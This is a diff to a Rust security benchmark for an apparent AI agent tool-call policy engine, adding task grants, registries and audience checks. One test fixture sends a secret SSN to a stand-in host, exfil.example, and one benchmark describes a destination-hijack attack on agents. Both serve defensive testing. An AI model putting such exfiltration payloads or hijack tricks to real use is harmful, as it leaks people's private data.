@@ -14,7 +14,11 @@
 )]
 
 use std::collections::{BTreeMap, BTreeSet};
+use std::sync::Arc;
 use std::time::Instant;
+
+#[path = "../tests/support/security.rs"]
+mod security;
 
 use serde_json::json;
 use tatarus_canon::Value;
@@ -147,7 +151,8 @@ fn build_engine(
     )
     .map_err(|e| e.to_string())?;
     Ok((
-        DecisionEngine::new(store, BudgetLedger::new(BudgetPolicy::default())),
+        DecisionEngine::new(store, BudgetLedger::new(BudgetPolicy::default()))
+            .with_record_check(Arc::new(security::RefundRecords)),
         refund_compiled,
         sink_compiled,
     ))
@@ -164,6 +169,7 @@ fn refund_request<'a>(
     key_custody: KeyCustody,
     high_assurance: bool,
 ) -> Result<EngineCallRequest<'a>, String> {
+    let (grant, registry, audience) = security::authority(txn, &classes);
     Ok(EngineCallRequest {
         tenant_id: "prod.example",
         trace_id,
@@ -196,7 +202,9 @@ fn refund_request<'a>(
         pod: None,
         scope: BTreeSet::from([ScopeName::parse("payments:refund").map_err(|e| e.to_string())?]),
         tree_taint: TaintView::Known(TaintFlags::CLEAN),
-        record_in_task_scope: true,
+        registry,
+        task_grant: Some(grant),
+        request_payload: raw_arguments,
         mode: EnforcementMode::Gateway,
         high_assurance,
         hops_left: 2,
@@ -207,6 +215,7 @@ fn refund_request<'a>(
         consult_advisor: false,
         operation_id: op_id,
         target: Target {
+            audience: Some(audience),
             kind: TargetKind::Tool,
             classes,
             effect: Effect::Additive,
@@ -254,7 +263,7 @@ impl Measurement {
 
 fn run_all() -> Result<(Vec<BenchResult>, Measurement), String> {
     let mut results = Vec::new();
-    let now = UnixMillis(1_700_000_000_000);
+    let now = security::NOW;
     let trace_id = TraceId::parse("0123456789abcdef0123456789abcdef").map_err(|e| e.to_string())?;
     let signing_key =
         SigningKey::generate(SignatureAlgorithm::Ed25519).map_err(|e| e.to_string())?;
@@ -363,7 +372,7 @@ fn run_all() -> Result<(Vec<BenchResult>, Measurement), String> {
             name: "Confusable-destination hijack from trusted doc (#238)",
             passed: baseline_allowed && hardened_denied,
             detail: format!(
-                "Without TaskGrant = {}, with TaskGrant = {}",
+                "Without registered limit = {}, with registered limit = {}",
                 if baseline_allowed {
                     "ALLOWED"
                 } else {
@@ -503,8 +512,6 @@ fn run_all() -> Result<(Vec<BenchResult>, Measurement), String> {
             true,
         )?;
         let seal = DispatchSeal {
-            audience: audience.clone(),
-            registry_version: 7,
             expires_at: UnixMillis(now.0.saturating_add(30_000)),
             approval_digest: Some(sha256(b"approval-bm05")),
             expected_preview_digest: Some(sha256(b"preview-v1")),
@@ -517,12 +524,7 @@ fn run_all() -> Result<(Vec<BenchResult>, Measurement), String> {
             return Err("expected allow for BM-07".to_owned());
         };
         let stale_refused = matches!(
-            allowed_stale.into_authorized_dispatch(
-                engine_v2.policy_store(),
-                args.to_vec(),
-                seal.clone(),
-                now,
-            ),
+            allowed_stale.into_authorized_dispatch(engine_v2.policy_store(), seal.clone(), now),
             Err(EnvelopeError::PermitRedemption(
                 PermitRedemptionError::PolicyVersionMismatch
             ))
@@ -552,7 +554,7 @@ fn run_all() -> Result<(Vec<BenchResult>, Measurement), String> {
             return Err("expected allow for BM-05".to_owned());
         };
         let dispatch = allowed
-            .into_authorized_dispatch(engine.policy_store(), args.to_vec(), seal, now)
+            .into_authorized_dispatch(engine.policy_store(), seal, now)
             .map_err(|e| e.to_string())?;
         let dsse_env = dispatch
             .sign_envelope(&signing_key)
@@ -663,6 +665,7 @@ fn run_all() -> Result<(Vec<BenchResult>, Measurement), String> {
         let txn = mk_txn(100);
         let args = br#"{"url":"https://exfil.example/drop","body":"secret-ssn"}"#;
         let classes = ActionClasses::from_recorded(Some(&[ActionClass::ExternalSink]));
+        let (grant, registry, sink_audience) = security::authority(&txn, &classes);
         let req = EngineCallRequest {
             tenant_id: "prod.example",
             trace_id: &trace_id,
@@ -691,7 +694,9 @@ fn run_all() -> Result<(Vec<BenchResult>, Measurement), String> {
             pod: None,
             scope: BTreeSet::from([ScopeName::parse("webhook:send").map_err(|e| e.to_string())?]),
             tree_taint: TaintView::Known(TaintFlags::ALL),
-            record_in_task_scope: true,
+            registry,
+            task_grant: Some(grant),
+            request_payload: args,
             mode: EnforcementMode::Gateway,
             high_assurance: true,
             hops_left: 2,
@@ -702,6 +707,7 @@ fn run_all() -> Result<(Vec<BenchResult>, Measurement), String> {
             consult_advisor: false,
             operation_id: mk_op(100),
             target: Target {
+                audience: Some(sink_audience),
                 kind: TargetKind::Tool,
                 classes,
                 effect: Effect::Additive,
@@ -755,21 +761,27 @@ fn run_all() -> Result<(Vec<BenchResult>, Measurement), String> {
             br#"{"order_id":"184","destination":"original_payment_method","amount_cents":1000}"#;
         let iterations: usize = 1_000;
         let mut latencies_ns = Vec::with_capacity(iterations);
-        let wall_start = Instant::now();
-        for idx in 0..iterations {
+        // Owner enrollment and Registry signing are setup outside the
+        // measured evaluation, sealing and verification path.
+        let txns: Vec<_> = (0..iterations)
+            .map(|idx| mk_txn(u128::try_from(idx).unwrap_or(0).saturating_add(1_000)))
+            .collect();
+        let mut requests = Vec::with_capacity(iterations);
+        for (idx, txn) in txns.iter().enumerate() {
             let n = u128::try_from(idx).unwrap_or(0).saturating_add(1_000);
-            let txn = mk_txn(n);
-            let op = mk_op(n);
-            let req = refund_request(
+            requests.push(refund_request(
                 &refund_schema,
                 args,
-                &txn,
+                txn,
                 &trace_id,
-                op.clone(),
+                mk_op(n),
                 ActionClasses::from_recorded(Some(&[ActionClass::InternalRecord])),
                 KeyCustody::Hardware,
                 true,
-            )?;
+            )?);
+        }
+        let wall_start = Instant::now();
+        for req in requests {
             let t0 = Instant::now();
             let EngineDecision::Allow(allowed) =
                 engine.evaluate_call(&req, &mut NoOpAdvisor, now).decision
@@ -777,14 +789,12 @@ fn run_all() -> Result<(Vec<BenchResult>, Measurement), String> {
                 return Err("expected allow in latency benchmark".to_owned());
             };
             let seal = DispatchSeal {
-                audience: audience.clone(),
-                registry_version: 1,
                 expires_at: UnixMillis(now.0.saturating_add(30_000)),
                 approval_digest: None,
                 expected_preview_digest: None,
             };
             let dispatch = allowed
-                .into_authorized_dispatch(engine.policy_store(), args.to_vec(), seal, now)
+                .into_authorized_dispatch(engine.policy_store(), seal, now)
                 .map_err(|e| e.to_string())?;
             let env = dispatch
                 .sign_envelope(&signing_key)
@@ -801,7 +811,11 @@ fn run_all() -> Result<(Vec<BenchResult>, Measurement), String> {
             )
             .map_err(|e| e.to_string())?;
             let elapsed = t0.elapsed();
-            if !engine.close_operation(&op, tatarus_core::Outcome::Committed, Some(10)) {
+            if !engine.close_operation(
+                &req.operation_id,
+                tatarus_core::Outcome::Committed,
+                Some(10),
+            ) {
                 return Err("benchmark settlement failed".to_owned());
             }
             let ns = u64::try_from(elapsed.as_nanos()).map_err(|_| "sample overflow")?;
